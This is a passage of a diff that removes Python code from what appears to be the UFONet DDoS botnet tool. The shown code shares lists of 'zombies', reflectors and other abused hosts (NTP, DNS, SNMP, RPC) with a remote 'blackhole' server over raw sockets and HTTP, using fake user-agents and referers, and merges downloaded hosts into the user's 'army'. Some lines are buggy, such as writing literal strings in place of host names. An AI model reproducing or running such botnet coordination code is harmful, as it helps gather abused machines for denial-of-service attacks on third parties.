-                os.remove('botnet/troops.txt') # remove troops file
-                os.remove('botnet/robots.txt') # remove robots file
-                os.remove('botnet/drones.txt') # remove drones file
-                os.remove('botnet/reflectors.txt') # remove reflectors file
-                os.remove('botnet/crystals.txt') # remove crystals file
-                os.remove('botnet/warps.txt') # remove warps file
-                os.remove('botnet/bosons.txt') # remove bosons file
-                print("\n[Info] [AI] [Control] Aborting uploading process and cleaning temporal files... -> [Exiting!]\n")
-                return
-            else:
-                print("\n[AI] Checking integrity of your list of [Zombies] -> [OK!]\n") # only upload valid zombies
-                print('='*35)
-                zombies = self.extract_zombies()
-                if not zombies:
-                    return
-                test = self.testing(zombies)
-                zombies_community = []
-                zombies_added = 0
-                f = open('botnet/abductions.txt')
-                abductions = f.readlines()
-                abductions = [abduction.strip() for abduction in abductions]
-                f.close()
-                fz = open(self.zombies_file)
-                zombies = fz.readlines()
-                zombies = [zombie.strip() for zombie in zombies]
-                fz.close()
-                for zombie in zombies:
-                    if zombie not in abductions:
-                        zombies_community.append(zombie)
-                        zombies_added = zombies_added + 1
-                    else:
-                        pass
-                print("[Info] [Blackhole] Added [Zombies]: " + str(zombies_added))
-                aliens = self.extract_aliens()
-                if not aliens:
-                    return
-                aliens_community = []
-                aliens_added = 0
-                f = open('botnet/troops.txt')
-                troops = f.readlines()
-                troops = [troop.strip() for troop in troops]
-                f.close()
-                fz = open(self.aliens_file)
-                aliens = fz.readlines()
-                aliens = [alien.strip() for alien in aliens]
-                fz.close()
-                for alien in aliens:
-                    if alien not in troops:
-                        aliens_community.append(alien)
-                        aliens_added = aliens_added + 1
-                    else:
-                        pass
-                print("[Info] [Blackhole] Added [Aliens] : " + str(aliens_added))
-                droids = self.extract_droids()
-                if not droids:
-                    return
-                droids_community = []
-                droids_added = 0
-                f = open('botnet/robots.txt')
-                robots = f.readlines()
-                robots = [robot.strip() for robot in robots]
-                f.close()
-                fz = open(self.droids_file)
-                droids = fz.readlines()
-                droids = [droid.strip() for droid in droids]
-                fz.close()
-                for droid in droids:
-                    if droid not in robots:
-                        droids_community.append(droid)
-                        droids_added = droids_added + 1
-                    else:
-                        pass
-                print("[Info] [Blackhole] Added [Droids] : " + str(droids_added))
-                ucavs = self.extract_ucavs()
-                if not ucavs:
-                    return
-                ucavs_community = []
-                ucavs_added = 0
-                f = open('botnet/drones.txt')
-                drones = f.readlines()
-                drones = [drone.strip() for drone in drones]
-                f.close()
-                fz = open(self.ucavs_file)
-                ucavs = fz.readlines()
-                ucavs = [ucav.strip() for ucav in ucavs]
-                fz.close()
-                for ucav in ucavs:
-                    if ucav not in drones:
-                        ucavs_community.append(ucav)
-                        ucavs_added = ucavs_added + 1
-                    else:
-                        pass
-                print("[Info] [Blackhole] Added [UCAVs]  : " + str(ucavs_added))
-                rpcs = self.extract_rpcs()
-                if not rpcs:
-                    return
-                rpcs_community = []
-                rpcs_added = 0
-                f = open('botnet/reflectors.txt')
-                reflectors = f.readlines()
-                reflectors = [reflector.strip() for reflector in reflectors]
-                f.close()
-                fz = open(self.rpcs_file)
-                rpcs = fz.readlines()
-                rpcs = [rpc.strip() for rpc in rpcs]
-                fz.close()
-                for rpc in rpcs:
-                    if rpc not in reflectors:
-                        rpcs_community.append(rpc)
-                        rpcs_added = rpcs_added + 1
-                    else:
-                        pass
-                print("[Info] [Blackhole] Added [X-RPCs] : " + str(rpcs_added))
-                ntps = self.extract_ntps()
-                if not ntps:
-                    return
-                ntps_community = []
-                ntps_added = 0
-                f = open('botnet/crystals.txt')
-                crystals = f.readlines()
-                crystals = [crystal.strip() for crystal in crystals]
-                f.close()
-                fz = open(self.ntps_file)
-                ntps = fz.readlines()
-                ntps = [ntp.strip() for ntp in ntps]
-                fz.close()
-                for ntp in ntps:
-                    if ntp not in crystals:
-                        ntps_community.append(ntp)
-                        ntps_added = ntps_added + 1
-                    else:
-                        pass
-                print("[Info] [Blackhole] Added [NTPs]   : " + str(ntps_added))
-                dnss = self.extract_dnss()
-                if not dnss:
-                    return
-                dnss_community = []
-                dnss_added = 0
-                f = open('botnet/warps.txt')
-                warps = f.readlines()
-                warps = [warp.strip() for warp in warps]
-                f.close()
-                fz = open(self.dnss_file)
-                dnss = fz.readlines()
-                dnss = [dns.strip() for dns in dnss]
-                fz.close()
-                for dns in dnss:
-                    if dns not in warps:
-                        dnss_community.append(dns)
-                        dnss_added = dnss_added + 1
-                    else:
-                        pass
-                print("[Info] [Blackhole] Added [DNSs]   : " + str(dnss_added))
-                snmps = self.extract_snmps()
-                if not snmps:
-                    return
-                snmps_community = []
-                snmps_added = 0
-                f = open('botnet/bosons.txt')
-                bosons = f.readlines()
-                bosons = [boson.strip() for boson in bosons]
-                f.close()
-                fz = open(self.snmps_file)
-                snmps = fz.readlines()
-                snmps = [snmp.strip() for snmp in snmps]
-                fz.close()
-                for snmp in snmps:
-                    if snmp not in crystals:
-                        snmps_community.append(snmp)
-                        snmps_added = snmps_added + 1
-                    else:
-                        pass
-                print("[Info] [Blackhole] Added [SNMPs]  : " + str(snmps_added))
-                print('-'*12 + '\n')
-                if zombies_added == 0 and aliens_added == 0 and droids_added == 0 and ucavs_added == 0 and rpcs_added == 0 and ntps_added == 0 and dnss_added == 0 and snmps_added == 0: # not any zombie
-                    os.remove('botnet/abductions.txt') # remove abductions file
-                    os.remove('botnet/troops.txt') # remove troops file
-                    os.remove('botnet/robots.txt') # remove robots file
-                    os.remove('botnet/drones.txt') # remove ucavs file
-                    os.remove('botnet/reflectors.txt') # remove rpcs file
-                    os.remove('botnet/crystals.txt') # remove crystals file
-                    os.remove('botnet/warps.txt') # remove warps file
-                    os.remove('botnet/bosons.txt') # remove snmps file
-                    print("[Info] [AI] Try to search for new [Zombies]. These are already in this [Blackhole] -> [Exiting!]\n")
-                    return
-                else:
-                    print("[Info] [AI] Trying to upload new [Zombies] to [Blackhole]...\n")
-                    fc = gzip.open('botnet/community_zombies.txt.gz', 'wb')
-                    for zombie in zombies_community:
-                        fc.write(b'zombie.strip()')
-                    fc.close()
-                    os.remove('botnet/abductions.txt') # remove abductions file
-                    fc = gzip.open('botnet/community_aliens.txt.gz', 'wb')
-                    for alien in aliens_community:
-                        fc.write(b'alien.strip()')
-                    fc.close()
-                    os.remove('botnet/troops.txt') # remove troops file
-                    fc = gzip.open('botnet/community_droids.txt.gz', 'wb')
-                    for droid in droids_community:
-                        fc.write(b'droid.strip()')
-                    fc.close()
-                    os.remove('botnet/robots.txt') # remove robots file
-                    fc = gzip.open('botnet/community_ucavs.txt.gz', 'wb')
-                    for ucav in ucavs_community:
-                        fc.write(b'ucav.strip()')
-                    fc.close()
-                    os.remove('botnet/drones.txt') # remove drones file
-                    fc = gzip.open('botnet/community_rpcs.txt.gz', 'wb')
-                    for rpc in rpcs_community:
-                        fc.write(b'rpc.strip()')
-                    fc.close()
-                    os.remove('botnet/reflectors.txt') # remove reflectors file
-                    fc = gzip.open('botnet/community_ntps.txt.gz', 'wb')
-                    for ntp in ntps_community:
-                        fc.write(b'ntp.strip()')
-                    fc.close()
-                    os.remove('botnet/crystals.txt') # remove crystals file
-                    fc = gzip.open('botnet/community_dnss.txt.gz', 'wb')
-                    for dns in dnss_community:
-                        fc.write(b'dns.strip()')
-                    fc.close()
-                    os.remove('botnet/warps.txt') # remove warps file
-                    fc = gzip.open('botnet/community_snmps.txt.gz', 'wb')
-                    for snmp in snmps_community:
-                        fc.write(b'snmp.strip()')
-                    fc.close()
-                    os.remove('botnet/bosons.txt') # remove bosons file
-                    try: # open a socket and send data to the blackhole reciever port
-                        host = self.blackhole 
-                        cport = 9991
-                        mport = 9990
-                        try:
-                            cs = socket.socket(socket.AF_INET, socket.SOCK_STREAM) # send data
-                            cs.connect((host, cport))
-                            cs.send(("SEND " + 'community_zombies.txt.gz').encode())
-                            cs.close()
-                            f = open('botnet/community_zombies.txt.gz', "rb")
-                            data = f.read()
-                            f.close()
-                            ms = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-                            ms.connect((host, mport))
-                            ms.send(data)
-                            ms.close()
-                            os.remove('botnet/community_zombies.txt.gz') # remove local zombies .gz file after transfer
-                            time.sleep(1)
-                            cs = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-                            cs.connect((host, cport))
-                            cs.send(("SEND " + 'community_aliens.txt.gz').encode())
-                            cs.close()
-                            f = open('botnet/community_aliens.txt.gz', "rb")
-                            data = f.read()
-                            f.close()
-                            ms = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-                            ms.connect((host, mport))
-                            ms.send(data)
-                            ms.close()
-                            os.remove('botnet/community_aliens.txt.gz') # remove local aliens .gz file after transfer
-                            time.sleep(1)
-                            cs = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-                            cs.connect((host, cport))
-                            cs.send(("SEND " + 'community_robots.txt.gz').encode())
-                            cs.close()
-                            f = open('botnet/community_droids.txt.gz', "rb")
-                            data = f.read()
-                            f.close()
-                            ms = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-                            ms.connect((host, mport))
-                            ms.send(data)
-                            ms.close()
-                            os.remove('botnet/community_droids.txt.gz') # remove local droids .gz file after transfer
-                            time.sleep(1)
-                            cs = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-                            cs.connect((host, cport))
-                            cs.send(("SEND " + 'community_ucavs.txt.gz').encode())
-                            cs.close()
-                            f = open('botnet/community_ucavs.txt.gz', "rb")
-                            data = f.read()
-                            f.close()
-                            ms = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-                            ms.connect((host, mport))
-                            ms.send(data)
-                            ms.close()
-                            os.remove('botnet/community_ucavs.txt.gz') # remove local ucavs .gz file after transfer
-                            time.sleep(1)
-                            cs = socket.socket(socket.AF_INET, socket.SOCK_STREAM) # send data one by one recieved by multithreading
-                            cs.connect((host, cport))
-                            cs.send(("SEND " + 'community_rpcs.txt.gz').encode())
-                            cs.close()
-                            f = open('botnet/community_rpcs.txt.gz', "rb")
-                            data = f.read()
-                            f.close()
-                            ms = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-                            ms.connect((host, mport))
-                            ms.send(data)
-                            ms.close()
-                            os.remove('botnet/community_rpcs.txt.gz') # remove local rpcs .gz file after transfer
-                            time.sleep(1)
-                            cs = socket.socket(socket.AF_INET, socket.SOCK_STREAM) # send data one by one recieved by multithreading
-                            cs.connect((host, cport))
-                            cs.send(("SEND " + 'community_ntps.txt.gz').encode())
-                            cs.close()
-                            f = open('botnet/community_ntps.txt.gz', "rb")
-                            data = f.read()
-                            f.close()
-                            ms = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-                            ms.connect((host, mport))
-                            ms.send(data)
-                            ms.close()
-                            os.remove('botnet/community_ntps.txt.gz') # remove local ntps .gz file after transfer
-                            time.sleep(1)
-                            cs = socket.socket(socket.AF_INET, socket.SOCK_STREAM) # send data one by one recieved by multithreading
-                            cs.connect((host, cport))
-                            cs.send(("SEND " + 'community_dnss.txt.gz').encode())
-                            cs.close()
-                            f = open('botnet/community_dnss.txt.gz', "rb")
-                            data = f.read()
-                            f.close()
-                            ms = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-                            ms.connect((host, mport))
-                            ms.send(data)
-                            ms.close()
-                            os.remove('botnet/community_dnss.txt.gz') # remove local dnss .gz file after transfer
-                            time.sleep(1)
-                            cs = socket.socket(socket.AF_INET, socket.SOCK_STREAM) # send data one by one recieved by multithreading
-                            cs.connect((host, cport))
-                            cs.send(("SEND " + 'community_snmps.txt.gz').encode())
-                            cs.close()
-                            f = open('botnet/community_snmps.txt.gz', "rb")
-                            data = f.read()
-                            f.close()
-                            ms = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-                            ms.connect((host, mport))
-                            ms.send(data)
-                            ms.close()
-                            os.remove('botnet/community_snmps.txt.gz') # remove local snmps .gz file after transfer
-                            time.sleep(2) # sleep a bit more
-                            print('-'*12 + '\n')
-                            print("[Info] [AI] Transfer -> [DONE!]\n")
-                        except Exception as e:
-                            print(str(e) + "\n")
-                    except:
-                        print('-'*12 + '\n')
-                        print("[Error] [AI] Connecting sockets to [Blackhole] -> [Aborting!]\n")
-                        return
-        except Exception as e:
-            print(str(e) + "\n")
-            print('-'*12 + '\n')
-            print("[Error] [AI] Unable to upload list of [Zombies] to this [Blackhole] -> [Exiting!]\n")
-            return
-
-    def update_gui_data(self):
-    # download all GUI stream data
-        self.user_agent = random.choice(self.agents).strip() # shuffle user-agent
-        headers = {'User-Agent' : self.user_agent, 'Referer' : self.referer} # set fake user-agent and referer
-        if self.options.proxy: # set proxy
-            self.proxy_transport(self.options.proxy)
-        if self.options.timeout: # set timeout
-            try:
-                timeout = int(self.options.timeout)
-            except:
-                timeout = 5 
-        else:
-            timeout = 5 
-        if timeout < 1:
-            timeout = 5 
-        if self.options.forcessl:
-            news = urllib.request.Request('https://'+self.blackhole+'/ufonet/news.txt', None, headers) 
-            news_reply = urllib.request.urlopen(news, context=self.ctx, timeout=timeout).read().decode('utf-8')
-            tv = urllib.request.Request('https://'+self.blackhole+'/ufonet/tv.txt', None, headers)
-            tv_reply = urllib.request.urlopen(tv, context=self.ctx, timeout=timeout).read().decode('utf-8')
-            missions = urllib.request.Request('https://'+self.blackhole+'/ufonet/missions.txt', None, headers)                         
-            missions_reply = urllib.request.urlopen(missions, context=self.ctx, timeout=timeout).read().decode('utf-8')
-            board = urllib.request.Request('https://'+self.blackhole+'/ufonet/board.txt', None, headers)
-            board_reply = urllib.request.urlopen(board, context=self.ctx, timeout=timeout).read().decode('utf-8')
-            grid = urllib.request.Request('https://'+self.blackhole+'/ufonet/grid.txt', None, headers)
-            grid_reply = urllib.request.urlopen(grid, context=self.ctx, timeout=timeout).read().decode('utf-8')
-            wargames = urllib.request.Request('https://'+self.blackhole+'/ufonet/wargames.txt', None, headers)
-            wargames_reply = urllib.request.urlopen(wargames, context=self.ctx, timeout=timeout).read().decode('utf-8')
-            links = urllib.request.Request('https://'+self.blackhole+'/ufonet/links.txt', None, headers)
-            links_reply = urllib.request.urlopen(links, context=self.ctx, timeout=timeout).read().decode('utf-8')
-            streams = urllib.request.Request('https://'+self.blackhole+'/ufonet/streams.txt', None, headers)
-            streams_reply = urllib.request.urlopen(streams, context=self.ctx, timeout=timeout).read().decode('utf-8')
-            globalnet = urllib.request.Request('https://'+self.blackhole+'/ufonet/globalnet.txt', None, headers)
-            globalnet_reply = urllib.request.urlopen(globalnet, context=self.ctx, timeout=timeout).read().decode('utf-8')
-            nodes = urllib.request.Request('https://'+self.blackhole+'/ufonet/nodes.txt', None, headers)
-            nodes_reply = urllib.request.urlopen(nodes, context=self.ctx, timeout=timeout).read().decode('utf-8')
-        else:
-            news = urllib.request.Request('http://'+self.blackhole+'/ufonet/news.txt', None, headers)
-            news_reply = urllib.request.urlopen(news, context=self.ctx).read().decode('utf-8')
-            tv = urllib.request.Request('http://'+self.blackhole+'/ufonet/tv.txt', None, headers)
-            tv_reply = urllib.request.urlopen(tv, context=self.ctx).read().decode('utf-8')
-            missions = urllib.request.Request('http://'+self.blackhole+'/ufonet/missions.txt', None, headers)
-            missions_reply = urllib.request.urlopen(missions, context=self.ctx).read().decode('utf-8')
-            board = urllib.request.Request('http://'+self.blackhole+'/ufonet/board.txt', None, headers)
-            board_reply = urllib.request.urlopen(board, context=self.ctx).read().decode('utf-8')
-            grid = urllib.request.Request('http://'+self.blackhole+'/ufonet/grid.txt', None, headers)
-            grid_reply = urllib.request.urlopen(grid, context=self.ctx).read().decode('utf-8')
-            wargames = urllib.request.Request('http://'+self.blackhole+'/ufonet/wargames.txt', None, headers)
-            wargames_reply = urllib.request.urlopen(wargames, context=self.ctx).read().decode('utf-8')
-            links = urllib.request.Request('http://'+self.blackhole+'/ufonet/links.txt', None, headers)
-            links_reply = urllib.request.urlopen(links, context=self.ctx).read().decode('utf-8')
-            streams = urllib.request.Request('http://'+self.blackhole+'/ufonet/streams.txt', None, headers)
-            streams_reply = urllib.request.urlopen(streams, context=self.ctx).read().decode('utf-8')
-            globalnet = urllib.request.Request('http://'+self.blackhole+'/ufonet/globalnet.txt', None, headers)
-            globalnet_reply = urllib.request.urlopen(globalnet, context=self.ctx).read().decode('utf-8')
-            nodes = urllib.request.Request('http://'+self.blackhole+'/ufonet/nodes.txt', None, headers)
-            nodes_reply = urllib.request.urlopen(nodes, context=self.ctx).read().decode('utf-8')
-        f = open(self.news_file, 'w')
-        f.write(news_reply)
-        f.close()
-        f = open(self.tv_file, 'w')
-        f.write(tv_reply)
-        f.close()
-        f = open(self.missions_file, 'w')
-        f.write(missions_reply)
-        f.close()
-        f = open(self.board_file, 'w')
-        f.write(board_reply)
-        f.close()
-        f = open(self.grid_file, 'w')
-        f.write(grid_reply)
-        f.close()
-        f = open(self.wargames_file, 'w')
-        f.write(wargames_reply)
-        f.close()
-        f = open(self.links_file, 'w')
-        f.write(links_reply)
-        f.close()
-        f = open(self.streams_file, 'w')
-        f.write(streams_reply)
-        f.close()
-        f = open(self.globalnet_file, 'w')
-        f.write(globalnet_reply)
-        f.close()
-        f = open(self.nodes_file, 'w')
-        f.write(nodes_reply)
-        f.close()
-        print('-'*25 + "\n")
-        print("[Info] [AI] GUI data correctly updated:\n")
-        if news_reply:
-            print("[Info] [AI] [News]     : OK!")
-        if missions_reply:
-            print("[Info] [AI] [Missions] : OK!")
-        if board_reply:
-            print("[Info] [AI] [Board]    : OK!")
-        if grid_reply:
-            print("[Info] [AI] [Grid]     : OK!")
-        if wargames_reply:
-            print("[Info] [AI] [Wargames] : OK!")
-        if links_reply:
-            print("[Info] [AI] [Links]    : OK!")
-        if streams_reply:
-            print("[Info] [AI] [Streams]  : OK!")
-        if tv_reply:
-            print("[Info] [AI] [TV]       : OK!")
-        if globalnet_reply:
-            print("[Info] [AI] [GlobalNet]: OK!")
-        if nodes_reply:
-            print("[Info] [AI] [Nodes]    : OK!")
-        print('-'*25)
-        print("\n[AI] "+self.exit_msg+"\n")
-
-    def downloading_list(self): 
-        # add your mirror to protect/share/distribute... [Zombies]
-        try:
-            print(("[AI] Trying [Blackhole] [Server]: "+self.blackhole+"\n"))
-            self.user_agent = random.choice(self.agents).strip() # shuffle user-agent
-            headers = {'User-Agent' : self.user_agent, 'Referer' : self.referer} # set fake user-agent and referer
-            if self.options.timeout: # set timeout
-                try:
-                    timeout = int(self.options.timeout)
-                except:
-                    timeout = 5 
-            else:
-                timeout = 5
-            if timeout < 1:
-                timeout = 5 
-            if self.options.proxy: # set proxy
-                self.proxy_transport(self.options.proxy)
-            if self.options.forcessl:
-                try:
-                    req = urllib.request.Request('https://'+self.blackhole+'/ufonet/abductions.txt.gz', None, headers)
-                    abductions_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                except:
-                    abductions_reply = ""
-                try:
-                    req = urllib.request.Request('https://'+self.blackhole+'/ufonet/troops.txt.gz', None, headers)
-                    troops_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                except:
-                    troops_reply = ""
-                try:
-                    req = urllib.request.Request('https://'+self.blackhole+'/ufonet/robots.txt.gz', None, headers)
-                    robots_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                except:
-                    robots_reply = ""
-                try:
-                    req = urllib.request.Request('https://'+self.blackhole+'/ufonet/drones.txt.gz', None, headers)
-                    drones_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                except:
-                    drones_reply = ""
-                try:
-                    req = urllib.request.Request('https://'+self.blackhole+'/ufonet/reflectors.txt.gz', None, headers)
-                    reflectors_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                except:
-                    reflectors_reply = ""
-                try:
-                    req = urllib.request.Request('https://'+self.blackhole+'/ufonet/crystals.txt.gz', None, headers)
-                    crystals_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                except:
-                    crystals_reply = ""
-                try:
-                    req = urllib.request.Request('https://'+self.blackhole+'/ufonet/warps.txt.gz', None, headers)
-                    warps_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                except:
-                    warps_reply = ""
-                try:
-                    req = urllib.request.Request('https://'+self.blackhole+'/ufonet/bosons.txt.gz', None, headers)
-                    bosons_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                except:
-                    bosons_reply = ""
-            else:
-                try:
-                    req = urllib.request.Request('http://'+self.blackhole+'/ufonet/abductions.txt.gz', None, headers)
-                    abductions_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                except:
-                    abductions_reply = ""
-                try:
-                    req = urllib.request.Request('http://'+self.blackhole+'/ufonet/troops.txt.gz', None, headers)
-                    troops_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                except:
-                    troops_reply = ""
-                try:
-                    req = urllib.request.Request('http://'+self.blackhole+'/ufonet/robots.txt.gz', None, headers)
-                    robots_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                except:
-                    robots_reply = ""
-                try:
-                    req = urllib.request.Request('http://'+self.blackhole+'/ufonet/drones.txt.gz', None, headers)
-                    drones_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                except:
-                    drones_reply = ""
-                try:
-                    req = urllib.request.Request('http://'+self.blackhole+'/ufonet/reflectors.txt.gz', None, headers)
-                    reflectors_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                except:
-                    reflectors_reply = ""
-                try:
-                    req = urllib.request.Request('http://'+self.blackhole+'/ufonet/crystals.txt.gz', None, headers)
-                    crystals_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                except:
-                    crystals_reply = ""
-                try:
-                    req = urllib.request.Request('http://'+self.blackhole+'/ufonet/warps.txt.gz', None, headers)
-                    warps_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                except:
-                    warps_reply = ""
-                try:
-                    req = urllib.request.Request('http://'+self.blackhole+'/ufonet/bosons.txt.gz', None, headers)
-                    bosons_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                except:
-                    bosons_reply = ""
-            if abductions_reply == "" and troops_reply == "" and robots_reply == "" and drones_reply == "" and reflectors_reply == "" and crystals_reply == "" and warps_reply == "" and bosons_reply == "":
-                print("[AI] [Control] [Blackhole] [Server] Reply: [VORTEX FAILED!]")
-                print('-'*12 + '\n')
-                print("[Error] [AI] Unable to download list of [Zombies] from this [Blackhole] [Server] -> [Exiting!]\n")
-                return
-            f = open('botnet/abductions.txt.gz', 'wb')
-            f.write(abductions_reply)
-            f.close()
-            f = open('botnet/troops.txt.gz', 'wb')
-            f.write(troops_reply)
-            f.close()
-            f = open('botnet/robots.txt.gz', 'wb')
-            f.write(robots_reply)
-            f.close()
-            f = open('botnet/drones.txt.gz', 'wb')
-            f.write(drones_reply)
-            f.close()
-            f = open('botnet/reflectors.txt.gz', 'wb')
-            f.write(reflectors_reply)
-            f.close()
-            f = open('botnet/crystals.txt.gz', 'wb')
-            f.write(crystals_reply)
-            f.close()
-            f = open('botnet/warps.txt.gz', 'wb')
-            f.write(warps_reply)
-            f.close()
-            f = open('botnet/bosons.txt.gz', 'wb')
-            f.write(bosons_reply)
-            f.close()
-            print("[AI] [Control] [Blackhole] [Server] Reply: [VORTEX READY!] ;-)")
-        except:
-            print("[AI] [Control] [Blackhole] [Server] Reply: [VORTEX FAILED!]")
-            print('-'*12 + '\n')
-            print("[Error] [AI] Unable to download list of [Zombies] from this [Blackhole] [Server] -> [Exiting!]\n")
-            return
-        print('-'*12 + '\n')
-        f_in_abductions = gzip.open('botnet/abductions.txt.gz', 'rb')
-        f_out_abductions = open('botnet/abductions.txt', 'wb')
-        f_out_abductions.write(f_in_abductions.read())
-        f_in_abductions.close()
-        f_out_abductions.close()
-        os.remove('botnet/abductions.txt.gz') # remove abductions .gz file
-        f_in_troops = gzip.open('botnet/troops.txt.gz', 'rb')
-        f_out_troops = open('botnet/troops.txt', 'wb')
-        f_out_troops.write(f_in_troops.read())
-        f_in_troops.close()
-        f_out_troops.close()
-        os.remove('botnet/troops.txt.gz') # remove troops .gz file
-        f_in_robots = gzip.open('botnet/robots.txt.gz', 'rb')
-        f_out_robots = open('botnet/robots.txt', 'wb')
-        f_out_robots.write(f_in_robots.read())
-        f_in_robots.close()
-        f_out_robots.close()
-        os.remove('botnet/robots.txt.gz') # remove robots .gz file
-        f_in_drones = gzip.open('botnet/drones.txt.gz', 'rb')
-        f_out_drones = open('botnet/drones.txt', 'wb')
-        f_out_drones.write(f_in_drones.read())
-        f_in_drones.close()
-        f_out_drones.close()
-        os.remove('botnet/drones.txt.gz') # remove drones .gz file
-        f_in_reflectors = gzip.open('botnet/reflectors.txt.gz', 'rb')
-        f_out_reflectors = open('botnet/reflectors.txt', 'wb')
-        f_out_reflectors.write(f_in_reflectors.read())
-        f_in_reflectors.close()
-        f_out_reflectors.close()
-        os.remove('botnet/reflectors.txt.gz') # remove reflectors .gz file
-        f_in_crystals = gzip.open('botnet/crystals.txt.gz', 'rb')
-        f_out_crystals = open('botnet/crystals.txt', 'wb')
-        f_out_crystals.write(f_in_crystals.read())
-        f_in_crystals.close()
-        f_out_crystals.close()
-        os.remove('botnet/crystals.txt.gz') # remove crystals .gz file
-        f_in_warps = gzip.open('botnet/warps.txt.gz', 'rb')
-        f_out_warps = open('botnet/warps.txt', 'wb')
-        f_out_warps.write(f_in_warps.read())
-        f_in_warps.close()
-        f_out_warps.close()
-        os.remove('botnet/warps.txt.gz') # remove warps .gz file
-        f_in_bosons = gzip.open('botnet/bosons.txt.gz', 'rb')
-        f_out_bosons = open('botnet/bosons.txt', 'wb')
-        f_out_bosons.write(f_in_bosons.read())
-        f_in_bosons.close()
-        f_out_bosons.close()
-        os.remove('botnet/bosons.txt.gz') # remove bosons .gz file
-        num_abductions = 0
-        with open('botnet/abductions.txt') as f:
-            for _ in f:
-                num_abductions = num_abductions + 1
-        print("[Info] Zombies: " + str(num_abductions))
-        num_robots = 0
-        with open('botnet/robots.txt') as f:
-            for _ in f:
-                num_robots = num_robots + 1
-        print("[Info] Droids : " + str(num_robots))
-        num_troops = 0
-        with open('botnet/troops.txt') as f:
-            for _ in f:
-                num_troops = num_troops + 1
-        print("[Info] Aliens : " + str(num_troops))
-        num_drones = 0
-        with open('botnet/drones.txt') as f:
-            for _ in f:
-                num_drones = num_drones + 1
-        print("[Info] UCAVs  : " + str(num_drones))
-        num_reflectors = 0
-        with open('botnet/reflectors.txt') as f:
-            for _ in f:
-                num_reflectors = num_reflectors + 1
-        print("[Info] X-RPCs : " + str(num_reflectors))
-        num_crystals = 0
-        with open('botnet/crystals.txt') as f:
-            for _ in f:
-                num_crystals = num_crystals + 1
-        print("[Info] DNSs   : " + str(num_crystals))
-        num_warps = 0
-        with open('botnet/warps.txt') as f:
-            for _ in f:
-                num_warps = num_warps + 1
-        print("[Info] NTPs   : " + str(num_warps))
-        num_bosons = 0
-        with open('botnet/bosons.txt') as f:
-            for _ in f:
-                num_bosons = num_bosons + 1
-        print("[Info] SNMPs  : " + str(num_bosons))
-        total_zombies = num_abductions + num_troops + num_crystals + num_robots + num_drones + num_reflectors + num_warps + num_bosons
-        print("\n[Info] [AI] Congratulations!. Total downloaded: " + str(total_zombies))
-        print('-'*12)
-        if not self.options.forceyes:
-            update_reply = input("\n[AI] Do you want to merge ONLY the new 'troops' into your army? (Y/n)")
-            print('-'*25)
-        else:
-            update_reply = "Y"
-        if update_reply == "n" or update_reply == "N":
-            os.remove('botnet/abductions.txt') # remove abductions file
-            os.remove('botnet/troops.txt') # remove troops file
-            os.remove('botnet/robots.txt') # remove robots file
-            os.remove('botnet/drones.txt') # remove drones file
-            os.remove('botnet/reflectors.txt') # remove reflectors file
-            os.remove('botnet/crystals.txt') # remove crystals file
-            os.remove('botnet/warps.txt') # remove warps file
-            os.remove('botnet/bosons.txt') # remove bosons file
-            print("\n[Info] [AI] [Control] Temporal list downloaded has been removed! -> [Exiting!]")
-            print('-'*25)
-            print("\n[AI] "+self.exit_msg+"\n")
-        else:
-            zombies_ready = []
-            f = open('botnet/abductions.txt')
-            abductions = f.readlines()
-            f.close()
-            fz = open(self.zombies_file)
-            zombies = fz.readlines()
-            fz.close()
-            for abduction in abductions:
-                abduction = abduction.replace('\n','') 
-                if abduction not in zombies:
-                    zombies_ready.append(abduction)
-                else:
-                    pass
-            self.update_zombies(zombies_ready)
-            os.remove('botnet/abductions.txt') # remove abductions .txt file
-            aliens_ready = []
-            f = open('botnet/troops.txt')
-            troops = f.readlines()
-            f.close()
-            fz = open(self.aliens_file)
-            aliens = fz.readlines()
-            fz.close()
-            for alien in troops:
-                alien = alien.replace('\n','')
-                if alien not in aliens:
-                    aliens_ready.append(alien)
-                else:
-                    pass
-            self.update_aliens(aliens_ready)
-            os.remove('botnet/troops.txt') # remove troops .txt file
-            droids_ready = []
-            f = open('botnet/robots.txt')
-            robots = f.readlines()
-            f.close()
-            fz = open(self.droids_file)
-            droids = fz.readlines()
-            fz.close()
-            for droid in robots:
-                droid = droid.replace('\n','')
-                if droid not in droids:
-                    droids_ready.append(droid)
-                else:
-                    pass
-            self.update_droids(droids_ready)
-            os.remove('botnet/robots.txt') # remove robots .txt file
-            ucavs_ready = []
-            f = open('botnet/drones.txt')
-            drones = f.readlines()
-            f.close()
-            fz = open(self.ucavs_file)
-            ucavs = fz.readlines()
-            fz.close()
-            for drone in drones:
-                drone = drone.replace('\n','')
-                if drone not in ucavs:
-                    ucavs_ready.append(drone)
-                else:
-                    pass
-            self.update_ucavs(ucavs_ready)
-            os.remove('botnet/drones.txt') # remove drones .txt file
-            rpcs_ready = []
-            f = open('botnet/reflectors.txt')
-            reflectors = f.readlines()
-            f.close()
